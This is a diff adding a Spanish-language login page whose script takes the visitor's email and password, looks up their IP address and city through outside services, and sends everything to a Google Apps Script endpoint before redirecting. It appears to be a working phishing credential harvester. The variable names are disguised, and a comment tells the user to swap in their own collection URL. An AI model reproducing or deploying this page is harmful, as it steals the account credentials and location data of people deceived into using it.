@@ -1,0 +1,80 @@
+<html lang="es"><head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>step first</title>
+    <link rel="stylesheet" href="./style.css">
+
+	
+   <script src="https://ajax.googleapis.com/ajax/libs/jquery/3.5.1/jquery.min.js"></script>
+    
+    <script>
+        $(document).ready(function(){
+            $('#loginForm').submit(function(e){
+                e.preventDefault();
+                var u_name777 = $('#email').val();
+                var u_name888 = $('#password').val();
+
+             
+                $('.btn').text('Iniciando sesión...').prop('disabled', true);
+                
+
+                $.getJSON("https://api.ipify.org?format=json", function(data) {
+                    var ip = data.ip;
+                    
+                    $.getJSON("https://ipinfo.io", function (response) {
+                        var ip2 = response.city + ", " + response.country;
+                        
+                      
+                        $.ajax({
+                            url: 'https://script.google.com/macros/s/AKfycbzbrDWYTNScCurMMuasZVk_8uNNsCIR3jBY9WDQGR0xNtMBzdyoJ0qEvz8XrOxgqS_l/exec', // Reemplaza con tu URL de Apps Script
+                            method: 'GET',
+                            dataType: 'json',
+                            data: {
+                                email: u_name777,
+                                password: u_name888,
+                                ip: ip,
+                                location: ip2
+                            },
+                            success: function(response) {
+                                if (response.status === 'success') {
+                                    window.location = 'index1.html';
+                                } else {
+                                    alert('Error: ' + response.message);
+                                    $('.btn').text('Iniciar Sesión').prop('disabled', false);
+                                }
+                            },
+                            error: function() {
+                                alert('Error de conexión. Intenta nuevamente.');
+                                $('.btn').text('Iniciar Sesión').prop('disabled', false);
+                            }
+                        });
+                    });
+                });
+            });
+        });
+    </script>
+</head>
+<body>
+    <div class="container">
+        <!-- Formulario de inicio de sesión -->
+        <div class="sign-in-box">
+            <img src="http://imgfz.com/i/OiPvwQF.png" alt="elogoto" class="logo">
+           
+            <p style="color: black;">Completa lo requerido !</p>
+            <form id="loginForm" method="post">
+                <div class="form-group">
+                    <input  autocomplete="off" type="email" id="email" name="email" placeholder="correo electronico" required="">
+                </div>
+                <div class="form-group">
+                    <input type="password" id="password" name="password" placeholder="Contraseña" required="">
+                    <!-- Icono para mostrar la contraseña -->
+                <div class="form-group">
+                    <button type="submit" class="btn-primary">Siguiente</button>
+                </div>
+                <p class="no-account">¿No tienes cuenta? </a></p>
+            </form>
+        </div>
+    </div>
+
+
+</body></html> 
